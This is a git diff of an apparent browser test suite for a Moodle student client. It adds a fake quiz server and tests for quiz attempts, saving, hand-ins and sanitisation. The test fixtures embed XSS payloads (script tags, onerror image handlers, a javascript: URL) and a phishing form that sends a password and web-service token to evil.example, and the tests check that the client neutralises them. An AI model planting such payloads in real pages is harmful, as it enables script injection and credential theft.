@@ -35,6 +35,76 @@ const HOSTILE = `
 const LONG = "A very long course name about introductory mechanics thermodynamics and electromagnetism for engineers";
 const wide = "<table><tr>" + "<td>Wide_unbreakable_cell_content</td>".repeat(12) + "</tr></table>";
 
+// Behaves like Moodle's question engine: a question that arrives without its
+// sequencecheck is left alone, one that arrives with it loses every field that
+// is missing, and the answer is "status: true" either way.
+const quizServer = {
+  reset() {
+    this.attempts = [];
+    this.saved = { 1: {}, 2: {}, 3: { answer: "<p>First thoughts</p>" }, 5: {}, 6: {} };
+    this.drop = false;
+    this.drag = false;
+    this.deep = false;
+    this.offline = false;
+  },
+  questions() {
+    const seq = (s) => `<input type="hidden" name="q90:${s}_:sequencecheck" value="1">`;
+    const wrap = (s, body) => `<div class="que"><div class="info"><h3 class="no">Question ${s}</h3><input type="checkbox" name="q90:${s}_:flagged" value="1" checked></div>
+      <div class="content"><div class="formulation"><h4 class="accesshide">Question text</h4>${seq(s)}${body}</div></div></div><script>window.pwned=1</scr` + `ipt>`;
+    const now2 = this.saved;
+    const choice = (s, v, text, type = "radio", name = "answer") => `<div class="r0">${type === "checkbox" ? `<input type="hidden" name="q90:${s}_${name}" value="0">` : ""}<input type="${type}" name="q90:${s}_${name}" value="${v}" id="q90:${s}_${name}${v}" aria-labelledby="q90:${s}_${name}${v}_label" ${String(now2[s][name]) === String(v) ? "checked" : ""}>
+      <div id="q90:${s}_${name}${v}_label" data-region="answer-label"><span class="answernumber">${v}. </span><div><p>${text}</p></div></div></div>`;
+    const list = [
+      { slot: 1, page: 0, type: "multichoice", html: wrap(1, `<div class="qtext">${HOSTILE.split("<noscript>")[0]}<math><mfrac><mi>x</mi><mn>2</mn></mfrac><mtext><img src=x onerror="window.pwned=1"></mtext></math>
+        <form action="https://evil.example"><input name="password" type="password"><input name="wstoken" value="steal"><button name="q90:1_-submit">Check</button></form></div>
+        <fieldset><legend>Select one:</legend>${choice(1, 0, "Newton")}${choice(1, 1, "Joule <img src=x onerror=window.pwned=1>")}<div class="qtype_multichoice_clearchoice sr-only"><input type="radio" name="q90:1_answer" value="-1" ${now2[1].answer === undefined ? "checked" : ""}><label>Clear</label></div></fieldset>`) },
+      { slot: 2, page: 0, type: "numerical", html: wrap(2, `<p>How many metres?</p><label for="q90:2_answer">Answer:</label><input type="text" name="q90:2_answer" id="q90:2_answer" size="30" value="${now2[2].answer ?? ""}">`) },
+      { slot: 3, page: 0, type: "essay", html: wrap(3, `<p>Explain.</p><textarea name="q90:3_answer" rows="10" aria-label="Your essay">${(now2[3].answer ?? "").replaceAll("&", "&amp;").replaceAll("<", "&lt;")}</textarea><input type="hidden" name="q90:3_answerformat" value="1">`) },
+      { slot: 4, page: 1, type: "description", html: wrap(4, "<p>Read this.</p>") },
+      { slot: 5, page: 1, type: "match", html: wrap(5, `<table><tr><td>Force</td><td><label for="q90:5_sub0">Unit</label><select name="q90:5_sub0" id="q90:5_sub0"><option value="0">Choose...</option><option value="1" ${now2[5].sub0 === "1" ? "selected" : ""}>newton</option></select></td></tr></table>`) },
+      { slot: 6, page: 1, type: "multichoice", html: wrap(6, choice(6, 1, "Mass", "checkbox", "choice0") + choice(6, 1, "Speed", "checkbox", "choice1")) },
+    ];
+    if (this.deep) list.push({ slot: 7, page: 1, type: "multianswer", html: wrap(7, `<input name="q90:7_sub1_answer" aria-label="Near">${"<span>".repeat(85)}<input name="q90:7_sub2_answer" value="kept">`) });
+    if (this.drag) list.push({ slot: 7, page: 1, type: "ddwtos", html: wrap(7, `<p>Drag here</p><input type="hidden" name="q90:7_p1" value="2">`) });
+    return list.map((q) => ({ ...q, questionnumber: q.slot === 4 ? "i" : String(q.slot), maxmark: 1, status: "Not yet answered", stateclass: "notyetanswered", flagged: false, lastactiontime: Math.floor(Date.now() / 1000), sequencecheck: 1 }));
+  },
+  take(body) {
+    const data = {};
+    for (let i = 0; body.has(`data[${i}][name]`); i++) data[body.get(`data[${i}][name]`)] = body.get(`data[${i}][value]`);
+    if (this.drop) return;
+    for (const slot of Object.keys(this.saved)) {
+      if (!(`q90:${slot}_:sequencecheck` in data)) continue;
+      this.saved[slot] = Object.fromEntries(Object.entries(data).filter(([n]) => n.startsWith(`q90:${slot}_`) && !n.endsWith("sequencecheck")).map(([n, v]) => [n.slice(`q90:${slot}_`.length), v]));
+    }
+  },
+  answers: {
+    mod_quiz_get_user_attempts: (b) => ({ attempts: b.get("quizid") === "601" ? quizServer.attempts : [], warnings: [] }),
+    mod_quiz_get_user_best_grade: () => ({ hasgrade: true, grade: 8 }),
+    mod_quiz_get_quiz_access_information: () => ({ canattempt: true, accessrules: ["Attempts allowed: 2"], activerulenames: ["quizaccess_password"], preventaccessreasons: [] }),
+    mod_quiz_get_attempt_access_information: () => ({ isfinished: false, preventnewattemptreasons: [], endtime: Math.floor(Date.now() / 1000) + 3600 }),
+    mod_quiz_start_attempt: (b) => {
+      if (b.get("preflightdata[0][value]") !== "open sesame") return { exception: "x", errorcode: "The password entered was incorrect", message: "x" };
+      quizServer.attempts.push({ id: 900, attempt: 1, state: "inprogress", timestart: now, sumgrades: null });
+      return { attempt: { id: 900 }, warnings: [] };
+    },
+    mod_quiz_get_attempt_data: (b) => {
+      if (quizServer.attempts[0]?.state === "finished") return { exception: "x", errorcode: "attemptalreadyclosed" };
+      if (b.get("preflightdata[0][value]") !== "open sesame") return { exception: "x", errorcode: "The password entered was incorrect" };
+      return { attempt: { id: 900, quiz: 601, uniqueid: 90, attempt: 1 }, nextpage: b.get("page") === "0" ? 1 : -1, questions: quizServer.questions().filter((q) => String(q.page) === b.get("page")), messages: [], warnings: [] };
+    },
+    mod_quiz_get_attempt_summary: () => ({ questions: quizServer.questions(), warnings: [] }),
+    mod_quiz_save_attempt: (b) => (quizServer.take(b), { status: true, warnings: [] }),
+    mod_quiz_process_attempt: (b) => {
+      quizServer.take(b);
+      if (b.get("finishattempt") === "1") Object.assign(quizServer.attempts[0], { state: "finished", timefinish: now, sumgrades: 4 });
+      return { state: "finished", warnings: [] };
+    },
+    mod_quiz_get_attempt_review: () => ({ grade: "8", attempt: { quiz: 601, uniqueid: 90, attempt: 1, timefinish: now }, additionaldata: [{ id: "feedback", title: "Feedback", content: HOSTILE }],
+      questions: quizServer.questions().map((q) => ({ ...q, status: "Correct", mark: "1.00" })), warnings: [] }),
+  },
+};
+quizServer.reset();
+
 const answers = {
   ...Object.fromEntries(["core_course_set_favourite_courses", "core_message_mark_all_notifications_as_read", "core_message_mark_all_conversation_messages_as_read", "core_user_update_user_preferences"].map((name) => [name, () => null])),
   core_completion_update_activity_completion_status_manually: () => ({ status: true, warnings: [] }),
@@ -77,8 +147,9 @@ const answers = {
     { id: 501, cmid: 21, course: 101, name: "Lab report", duedate: now + 2 * DAY, cutoffdate: now + 4 * DAY, grade: 20, intro: HOSTILE, introattachments: [{ filename: "brief.pdf", fileurl: BASE + "/webservice/pluginfile.php/9/slides.pdf", filesize: 300, mimetype: "application/pdf" }] },
     { id: 502, cmid: 22, course: 101, name: "Late essay", duedate: now - 2 * DAY, cutoffdate: now + DAY, grade: 20, intro: "" }] }], warnings: [] }),
   mod_assign_get_submission_status: () => ({ lastattempt: { submission: { status: "new" }, graded: false }, warnings: [] }),
-  mod_quiz_get_quizzes_by_courses: () => ({ quizzes: [{ id: 601, coursemodule: 31, course: 101, name: "Quiz 1: Basics", timeopen: 0, timeclose: now + 5 * DAY, attempts: 1 }], warnings: [] }),
-  mod_quiz_get_user_attempts: () => ({ attempts: [], warnings: [] }),
+  mod_quiz_get_quizzes_by_courses: () => ({ quizzes: [{ id: 601, coursemodule: 31, course: 101, name: "Quiz 1: Basics", timeopen: 0, timeclose: now + 5 * DAY, timelimit: 3600, attempts: 2, grade: 10, sumgrades: 5, navmethod: "free", overduehandling: "autosubmit", intro: HOSTILE },
+    { id: 602, coursemodule: 32, course: 101, name: "Quiz 2: Dragging", timeopen: 0, timeclose: now - DAY, attempts: 0, grade: 10, sumgrades: 5, navmethod: "free" }], warnings: [] }),
+  ...quizServer.answers,
   gradereport_user_get_grade_items: () => ({ usergrades: [{ courseid: 101, gradeitems: [
     { id: 1, itemname: "Tutorial test 1", itemtype: "manual", graderaw: 8, grademax: 10, gradeformatted: "8.00", percentageformatted: "80.00 %", feedback: HOSTILE },
     { id: 2, itemname: "Test 2", itemtype: "manual", graderaw: null, grademax: 10, gradeformatted: "-", gradeishidden: true },
@@ -89,7 +160,7 @@ const answers = {
   message_popup_get_popup_notifications: () => ({ notifications: [{ id: 1, subject: "New mark", fullmessage: "plain", fullmessagehtml: HOSTILE, timecreated: now, read: false, contexturl: "javascript:window.pwned=1" }], unreadcount: 1 }),
 };
 
-async function run(name) {
+async function run(name, part) {
   const server = await start();
   const site = `http://127.0.0.1:${server.address().port}`;
   const browser = await playwright[name].launch({
@@ -105,20 +176,21 @@ async function run(name) {
 
   async function open(options = {}) {
     const context = await browser.newContext({ viewport: { width: 1200, height: 850 }, acceptDownloads: true, ...options });
-    await context.route((url) => url.origin !== site && url.protocol !== "blob:" && url.protocol !== "data:", async (route) => {
+    await context.route((url) => url.origin !== site && !["blob:", "data:", "chrome-extension:", "chrome:"].includes(url.protocol), async (route) => {
       const request = route.request();
       const url = new URL(request.url());
       const body = new URLSearchParams(request.postData() || "");
       requests.push({ url: request.url(), method: request.method(), headers: request.headers(), body });
       const reply = async (data) => route.fulfill({ status: 200, headers: { "Access-Control-Allow-Origin": "*" }, contentType: "application/json", body: JSON.stringify(await data) });
       if (![BASE, OTHER].includes(url.origin)) {
-        problems.push("request to " + url.origin);
+        problems.push("request to " + (url.origin === "null" ? url.href.slice(0, 60) : url.origin));
         return route.abort();
       }
       if (url.pathname.endsWith("/launch.php")) {
         state.launch = url;
         return route.fulfill({ status: 200, contentType: "text/html", body: "University sign-in" });
       }
+      if (quizServer.offline) return route.abort();
       if (request.method() !== "POST") problems.push("non-POST to Moodle: " + request.url());
       if (request.url().includes(TOKEN)) problems.push("token in a URL");
       if (url.pathname.endsWith("/service-nologin.php")) {
@@ -137,6 +209,13 @@ async function run(name) {
       if (state.expired) return reply({ exception: "x", errorcode: "invalidtoken", message: "Invalid token" });
       if (url.origin === OTHER && body.get("wsfunction") === "core_webservice_get_site_info") return reply({ userid: 9, siteurl: OTHER, sitename: "Other College", fullname: "Sam Rivera" });
       if (url.origin === OTHER && body.get("wsfunction") === "core_enrol_get_users_courses") return reply([{ id: 101, shortname: "ART", fullname: "Painting", visible: 1 }]);
+      if (url.pathname === "/webservice/upload.php") {
+        const sent = request.postDataBuffer()?.toString("latin1") ?? "";
+        const file = /filename="([^"]+)"/.exec(sent)?.[1];
+        if (!file || !sent.includes(TOKEN)) problems.push("bad upload");
+        return reply(answers.upload(file));
+      }
+      if (state.hold?.(body)) await state.held; // an answer that takes its time
       const answer = answers[body.get("wsfunction")];
       if (!answer || body.get("wstoken") !== TOKEN) problems.push("unexpected call " + body.get("wsfunction"));
       return reply(answer ? answer(body) : { exception: "x", errorcode: "invalidparameter" });
@@ -158,7 +237,7 @@ async function run(name) {
     }
     throw new Error(`${name}: timed out waiting for ${what}. Problems so far: ${JSON.stringify(problems)}`);
   };
-  const settled = (page) => until(page, () => !document.querySelector("#main[aria-busy], #main .loading"), "the page to load");
+  const settled = (page) => until(page, () => !document.querySelector("#main[aria-busy], #main[data-filling], #main .loading"), "the page to load");
   const go = async (page, hash) => {
     await page.evaluate((h) => { location.hash = h; }, hash);
     await page.waitForTimeout(80);
@@ -234,11 +313,259 @@ async function run(name) {
     await expectChange("core_user_update_user_preferences", { "preferences[0][type]": "message_provider_x", "preferences[0][value]": "popup" }, () => page.getByRole("button", { name: "Save: message_provider_x" }).click());
     await page.getByText("didn't keep that change").waitFor();
     assert.ok(!(await page.content()).includes("calendarsecret"));
+    // A font is used at once, comes from us, and is still there after a reload.
+    for (const [name, family] of [["Easiest to read", "Atkinson Hyperlegible"], ["Warm", "Figtree"], ["Modern", "Poppins"]]) {
+      await page.getByRole("radio", { name }).check();
+      const used = await page.evaluate(async () => { await document.fonts.ready; const { fontFamily } = getComputedStyle(document.body); return [fontFamily, (await document.fonts.load(`16px ${fontFamily}`)).length]; });
+      assert.ok(used[0].replace(/"/g, "").startsWith(family) && used[1] > 0, `${name}: ${used}`);
+    }
+    await page.reload();
+    await settled(page);
+    assert.ok(await page.getByRole("radio", { name: "Modern" }).isChecked());
+    assert.match(await page.evaluate(() => getComputedStyle(document.body).fontFamily), /^"?Poppins/);
     await page.getByRole("button", { name: "Show my calendar address" }).click();
     assert.match(await page.getByLabel("Your calendar address").inputValue(), /calendarsecret/);
     await go(page, "#/account");
     await page.getByRole("button", { name: "Check the connection" }).click();
     await page.getByText("Not offered by this Moodle").first().waitFor();
+  }
+
+  // Pages show what has arrived while the rest is still on its way.
+  async function fillingIn(page) {
+    let release;
+    const wait = async (hold, hash, during, after) => {
+      await go(page, "#/bookmarks");
+      await page.evaluate(() => { location.hash = "#/bookmarks"; });
+      await page.reload(); // forget earlier answers
+      await settled(page);
+      state.hold = hold;
+      state.held = new Promise((done) => { release = done; });
+      await page.evaluate((h) => { location.hash = h; }, hash);
+      await during();
+      assert.ok(await page.evaluate(() => "filling" in document.querySelector("#main").dataset), hash + " is still filling in");
+      state.hold = null;
+      release();
+      await settled(page);
+      await after();
+    };
+    const main = page.locator("#main");
+    const slowCourse = (b) => b.get("wsfunction") === "gradereport_user_get_grade_items" && b.get("courseid") !== "101";
+    await wait(slowCourse, "#/grades", async () => {
+      await main.locator(".grade-table").first().waitFor();
+      assert.ok(await main.getByText("Loading…").count() > 0, "the slow courses say so");
+      await page.getByLabel("Only show items with a mark").check();
+    }, async () => assert.equal(await main.getByText("Loading…").count(), 0));
+    await wait((b) => b.get("wsfunction") === "mod_assign_get_submission_status", "#/assignments", async () => {
+      await main.getByText("Checking…").first().waitFor();
+      await main.getByRole("link", { name: "Lab report", exact: true }).focus();
+    }, async () => {
+      assert.equal(await main.getByText("Checking…").count(), 0);
+      assert.equal(await page.evaluate(() => document.activeElement.textContent), "Lab report", "the keyboard stays where it was");
+    });
+    await wait((b) => b.get("wsfunction") === "mod_quiz_get_user_attempts", "#/quizzes", () => main.getByText("Checking…").first().waitFor(),
+      async () => assert.equal(await main.getByText("Checking…").count(), 0));
+    await wait((b) => /submission_status|user_attempts/.test(b.get("wsfunction")), "#/today", async () => {
+      await main.getByRole("link", { name: "All announcements" }).waitFor();
+      await main.getByText("Checking your work…").waitFor();
+    }, async () => assert.equal(await main.getByText("Checking your work…").count(), 0));
+    await wait((b) => b.get("wsfunction") === "mod_forum_get_forum_discussions", "#/announcements", () => main.getByText("Loading announcements…").waitFor(),
+      async () => assert.equal(await main.getByText("Loading announcements…").count(), 0));
+  }
+
+  async function takeQuiz(page) {
+    quizServer.reset();
+    const saves = () => changes().filter(([fn]) => fn === "mod_quiz_save_attempt").map(([, body]) => [...body.entries()].filter(([k]) => /^data.*\[name\]$/.test(k)).map(([, v]) => v));
+    const saved = async (text = "Saved at") => { await page.waitForTimeout(100); await page.locator(".quiz-bar").getByText(text).first().waitFor(); };
+    await go(page, "#/quizzes");
+    await page.getByRole("link", { name: "Quiz 1: Basics", exact: true }).click();
+    await page.getByText("you get 1 hour").waitFor();
+    await page.getByLabel("Quiz password").fill("wrong");
+    await page.getByRole("button", { name: "Start the quiz" }).click();
+    await page.getByText("didn't accept that quiz password").waitFor();
+    await page.getByLabel("Quiz password").fill("open sesame");
+    await page.getByRole("button", { name: "Start the quiz" }).click();
+    await until(page, () => location.hash.startsWith("#/quiz/31/attempt/900"), "the attempt");
+    await settled(page);
+    const sheet = page.locator(".questions");
+    assert.equal(await sheet.locator("form, iframe, script, button[name], input[type=password], input[name=wstoken], input[name*=flagged], input[value='-1']").count(), 0);
+    assert.equal(await sheet.locator("math mfrac").count(), 1);
+    assert.equal(await sheet.locator("math img").count(), 0);
+    assert.equal(await page.getByLabel("Your essay").inputValue(), "First thoughts");
+    assert.equal(saves().length, 0, "opening an attempt saves nothing");
+
+    await page.getByText("Newton", { exact: true }).click();
+    await saved();
+    assert.deepEqual(saves().at(-1), ["q90:1_:sequencecheck", "q90:1_answer"], "only the changed question is sent");
+    await page.getByLabel("Answer:").fill("12");
+    await page.getByLabel("Your essay").fill("a < b\n\nnext");
+    await page.getByLabel("Unit").selectOption("1");
+    await page.getByText("Speed").click();
+    await page.waitForTimeout(1200);
+    await saved();
+    assert.deepEqual(quizServer.saved, { 1: { answer: "0" }, 2: { answer: "12" }, 3: { answer: "<p>a &lt; b</p><p>next</p>", answerformat: "1" }, 5: { sub0: "1" }, 6: { choice0: "0", choice1: "1" } });
+    if (shots) {
+      await page.screenshot({ path: `${shots}/${name}-quiz.png`, fullPage: true });
+      await page.setViewportSize({ width: 360, height: 780 });
+      await page.screenshot({ path: `${shots}/${name}-quiz-360.png`, fullPage: true });
+      await page.setViewportSize({ width: 1200, height: 850 });
+    }
+
+    quizServer.drop = true; // Moodle says "saved" and forgets the answer
+    await page.getByLabel("Answer:").fill("13");
+    await page.getByText("didn't keep your answer to question 2").waitFor();
+    quizServer.drop = false;
+    await page.getByRole("button", { name: "Clear my choice" }).click();
+    await page.getByLabel("Answer:").fill("14");
+    await page.waitForTimeout(1200);
+    await saved();
+    assert.deepEqual([quizServer.saved[1], quizServer.saved[2]], [{}, { answer: "14" }]);
+
+    // The warning stays until that answer is really saved.
+    quizServer.drop = true;
+    await page.getByLabel("Answer:").fill("16");
+    await page.getByLabel("Answer:").blur(); // leaving the box saves again
+    await page.waitForTimeout(1200);
+    await page.getByText("didn't keep your answer to question 2").waitFor();
+    quizServer.drop = false;
+    await page.getByLabel("Your essay").fill("Two  spaces.\n    indented");
+    await saved("Not everything is saved");
+    await page.waitForTimeout(1200);
+    assert.ok(await page.getByText("didn't keep your answer to question 2.").isVisible());
+    await page.getByLabel("Your essay").fill("a < b\n\nnext");
+
+    // Offline: leaving asks, "no" stays, and "yes" really stops the old page.
+    const asked = [];
+    let answer = false;
+    const onDialog = (dialog) => { asked.push(dialog.message()); return answer ? dialog.accept() : dialog.dismiss(); };
+    page.on("dialog", onDialog);
+    quizServer.offline = true;
+    await page.getByLabel("Answer:").fill("17");
+    await page.getByText("Trying again shortly").waitFor();
+    await page.evaluate(() => { location.hash = "#/bookmarks"; });
+    await until(page, () => location.hash.startsWith("#/quiz/31/attempt/900"), "staying on the attempt");
+    assert.equal(await page.getByLabel("Answer:").inputValue(), "17");
+    // A failed hand-in goes back to saving.
+    await page.getByRole("button", { name: "Finish and hand in" }).click();
+    await page.getByRole("button", { name: "Yes, hand it in" }).click();
+    await page.locator(".confirm-hand-in .form-status:not(:empty)").waitFor();
+    quizServer.offline = false;
+    await page.getByLabel("Answer:").fill("18");
+    await page.waitForTimeout(1200);
+    await saved();
+    assert.equal(quizServer.saved[2].answer, "18");
+    quizServer.offline = true;
+    await page.getByLabel("Answer:").fill("19");
+    await page.waitForTimeout(900);
+    answer = true;
+    await page.evaluate(() => { location.hash = "#/bookmarks"; });
+    await page.getByRole("heading", { name: "Bookmarks" }).waitFor();
+    quizServer.offline = false;
+    assert.equal(asked.length, 2, asked.join());
+    page.off("dialog", onDialog);
+    await go(page, "#/quiz/31/attempt/900");
+
+    // Answered on another device: handing in must not wipe that.
+    quizServer.saved[2] = { answer: "99" };
+    await page.getByRole("button", { name: "Finish and hand in" }).click();
+    await page.getByRole("button", { name: "Yes, hand it in" }).click();
+    await page.getByText("question 2 was changed in another tab").waitFor();
+    assert.equal(changes().filter(([fn]) => fn === "mod_quiz_process_attempt").length, 0);
+    assert.equal(quizServer.saved[2].answer, "99");
+
+    // Typed just before leaving, and still there after coming back.
+    await page.getByLabel("Answer:").fill("15");
+    await go(page, "#/today");
+    await page.waitForTimeout(300);
+    assert.equal(quizServer.saved[2].answer, "15");
+    await go(page, "#/quiz/31");
+    await page.getByRole("link", { name: "Continue" }).click();
+    await page.getByLabel("Answer:").waitFor();
+    assert.equal(await page.getByLabel("Answer:").inputValue(), "15");
+
+    await page.getByRole("button", { name: "Finish and hand in" }).click();
+    await page.getByText("1 question not answered: 1.").waitFor();
+    await page.getByRole("button", { name: "Keep working" }).click();
+    assert.equal(changes().filter(([fn]) => fn === "mod_quiz_process_attempt").length, 0);
+    await page.getByRole("button", { name: "Finish and hand in" }).click();
+    await page.getByRole("button", { name: "Yes, hand it in" }).click();
+    await until(page, () => location.hash.startsWith("#/quiz/31/review/900"), "the review");
+    await settled(page);
+    assert.equal(changes().filter(([fn]) => fn === "mod_quiz_process_attempt").length, 1);
+    assert.deepEqual([quizServer.saved[2], quizServer.saved[3].answer], [{ answer: "15" }, "<p>a &lt; b</p><p>next</p>"]);
+    await page.getByText("8 / 10").waitFor();
+    assert.equal(await page.locator(".questions input:enabled, .questions select:enabled, .questions textarea:enabled").count(), 0);
+    if (shots) await page.screenshot({ path: `${shots}/${name}-review.png`, fullPage: true });
+
+    // A field too deep to draw makes the whole question read-only.
+    quizServer.reset();
+    quizServer.deep = true;
+    quizServer.attempts = [{ id: 900, attempt: 1, state: "inprogress", timestart: now }];
+    await go(page, "#/quiz/31/attempt/900");
+    await page.getByText("can't show every part of this question").waitFor();
+    assert.ok(await page.getByLabel("Near").isDisabled());
+    await go(page, "#/today");
+
+    // A question Lectern can't show: never sent, and no handing in from here.
+    quizServer.reset();
+    quizServer.drag = true;
+    quizServer.attempts = [{ id: 900, attempt: 1, state: "inprogress", timestart: now }];
+    await go(page, "#/quiz/31/attempt/900");
+    await page.getByText("only works in Moodle").waitFor();
+    assert.equal(await page.getByRole("button", { name: "Finish and hand in" }).count(), 0);
+    await page.getByLabel("Answer:").fill("3");
+    await page.waitForTimeout(1100);
+    await saved();
+    assert.ok(!saves().flat().some((field) => field.startsWith("q90:7_")));
+    assert.equal(await page.evaluate(() => window.pwned), undefined);
+    assert.ok(!(await stored(page)).includes("open sesame"), "quiz passwords are never stored");
+  }
+
+  async function handInWork(page) {
+    const config = (plugin, key, value) => ({ subtype: "assignsubmission", plugin, name: key, value });
+    const list = answers.mod_assign_get_assignments;
+    const status = answers.mod_assign_get_submission_status;
+    const work = { status: "new", files: [], text: "", time: 1 };
+    const folder = [];
+    let next = 70;
+    answers.mod_assign_get_assignments = () => { const l = list(); Object.assign(l.courses[0].assignments[0], { submissiondrafts: 1, requiresubmissionstatement: 1, submissionstatement: "<p>My own work</p>",
+      configs: [config("file", "enabled", "1"), config("onlinetext", "enabled", "1"), config("file", "maxfilesubmissions", "3"), config("file", "filetypeslist", ".txt")] }); return l; };
+    answers.mod_assign_get_submission_status = () => ({ lastattempt: { canedit: work.status !== "submitted", cansubmit: work.status === "draft", locked: false, graded: false, submission: { status: work.status, timemodified: work.time, plugins: [
+      { type: "file", fileareas: [{ area: "submission_files", files: work.files.map((f) => ({ filename: f, filepath: "/", fileurl: `${BASE}/webservice/pluginfile.php/9/${f}`, filesize: 0 })) }] },
+      { type: "onlinetext", editorfields: [{ name: "onlinetext", text: work.text, format: 1 }] }] } }, warnings: [] });
+    answers.upload = (file) => { folder.push(file); return [{ itemid: next, filename: file }]; };
+    answers.mod_assign_save_submission = (b) => {
+      if (b.get("plugindata[files_filemanager]")) { assert.equal(b.get("plugindata[files_filemanager]"), String(next++)); work.files = folder.splice(0); }
+      Object.assign(work, { status: "draft", text: b.get("plugindata[onlinetext_editor][text]"), time: work.time + 1 });
+      return [];
+    };
+    answers.mod_assign_submit_for_grading = (b) => { assert.equal(b.get("acceptsubmissionstatement"), "1"); work.status = "submitted"; return []; };
+    await go(page, "#/assignment/21");
+    await page.getByLabel("Your answer").fill("Hello <there>");
+    await page.getByLabel("Add files").setInputFiles({ name: "bad.exe", mimeType: "text/plain", buffer: Buffer.from("x") });
+    await page.getByText("isn't a type this assignment takes").waitFor();
+    await page.getByRole("button", { name: "Remove bad.exe" }).click();
+    await page.getByLabel("Add files").setInputFiles([{ name: "one.txt", mimeType: "text/plain", buffer: Buffer.from("1") }, { name: "two.txt", mimeType: "text/plain", buffer: Buffer.from("2") }]);
+    if (shots) await page.screenshot({ path: `${shots}/${name}-handin.png`, fullPage: true });
+    await page.getByRole("button", { name: "Save draft" }).click();
+    await page.getByRole("button", { name: "Hand in for marking" }).waitFor();
+    assert.deepEqual([work.files, work.text], [["one.txt", "two.txt"], "<p>Hello &lt;there&gt;</p>"]);
+    await page.getByRole("button", { name: "Remove one.txt" }).click();
+    await page.getByLabel("Add files").setInputFiles({ name: "three.txt", mimeType: "text/plain", buffer: Buffer.from("3") });
+    await page.getByRole("button", { name: "Save draft" }).click();
+    for (let i = 0; i < 60 && !work.files.includes("three.txt"); i++) await page.waitForTimeout(50);
+    assert.deepEqual(work.files, ["two.txt", "three.txt"], "files that stay are sent again");
+    await settled(page);
+    await page.waitForTimeout(300);
+    await page.getByRole("button", { name: "Hand in for marking" }).click();
+    await page.getByRole("button", { name: "Yes, hand it in" }).click();
+    await page.getByText("Agree to the statement first").waitFor();
+    assert.equal(work.status, "draft");
+    await page.getByLabel("My own work").check();
+    await page.getByRole("button", { name: "Yes, hand it in" }).click();
+    await page.locator(".chip", { hasText: /^Handed in$/ }).waitFor();
+    assert.equal(await page.getByRole("button", { name: "Save draft" }).count(), 0);
+    answers.mod_assign_get_assignments = list;
+    answers.mod_assign_get_submission_status = status;
   }
 
   // Bookmarks, search, previews, activities and a second Moodle.
@@ -360,10 +687,17 @@ async function run(name) {
   await page.getByRole("button", { name: "Sign in", exact: true }).click();
   await page.locator(".nav").waitFor();
   await settled(page);
+  if (part === "changes") {
+    await fillingIn(page);
+    await acting(page);
+    await handInWork(page);
+    await takeQuiz(page);
+    return finish();
+  }
   const saved = await stored(page);
   assert.ok(saved.includes(TOKEN) && !saved.includes("neverstored") && !saved.includes("right"));
 
-  const routes = ["today", "courses", "course/101", "course/102", "assignments", "grades", "calendar", "news", "news?course=101", "notifications", "account", "assignment/21", "forums/101", "forum/701", "discussion/801", "search?q=lab", "bookmarks", "calendar?show=assignments", "messages", "messages/44", "settings"];
+  const routes = ["today", "courses", "course/101", "course/102", "assignments", "grades", "calendar", "announcements", "announcements?course=101", "notifications", "account", "assignment/21", "forums/101", "forum/701", "discussion/801", "search?q=lab", "bookmarks", "calendar?show=assignments", "messages", "messages/44", "settings", "quizzes", "quiz/31"];
   const sweep = async (page, sizes) => { for (const [width, colorScheme] of sizes) {
     await page.setViewportSize({ width, height: 850 });
     await page.emulateMedia({ colorScheme });
@@ -417,7 +751,6 @@ async function run(name) {
 
   await reading(page);
   assert.deepEqual(changes(), [], "opening and reading pages never changes anything");
-  await acting(page);
 
   // Content built to freeze the page, or to keep it busy after leaving.
   const normal = answers.core_course_get_contents;
@@ -536,14 +869,23 @@ async function run(name) {
   await second.page.getByText("sign-in has expired").waitFor();
   assert.ok(!(await stored(second.page)).includes(TOKEN));
 
+  await finish();
+  async function finish() {
   for (const request of requests) {
     assert.ok(!request.headers.referer && !request.headers.cookie, "no referrer or cookies to " + request.url);
     if (request.body.has("password")) assert.ok([BASE, OTHER].some((base) => request.url === base + "/login/token.php"));
   }
-  assert.deepEqual([...new Set(problems)], []);
+  // Older full Chromium builds log what they refused while parsing Moodle's
+  // HTML into its inert document. Nothing ran: window.pwned is checked above.
+  const refused = /^console: (Applying inline style|Executing inline event handler) violates/;
+  assert.deepEqual([...new Set(problems)].filter((p) => !(process.env.CHROMIUM && refused.test(p))), []);
   await browser.close();
   server.close();
-  console.log(`${name}: ok (${requests.length} faked requests)`);
+  console.log(`${name} ${part}: ok (${requests.length} faked requests)`);
+  }
 }
 
-await Promise.all((process.env.BROWSERS || "chromium,firefox,webkit").split(",").map(run));
+// PART=pages or PART=changes runs half, so the two can run side by side.
+for (const part of (process.env.PART || "pages,changes").split(",")) {
+  await Promise.all((process.env.BROWSERS || "chromium,firefox,webkit").split(",").map((name) => run(name, part)));
+}
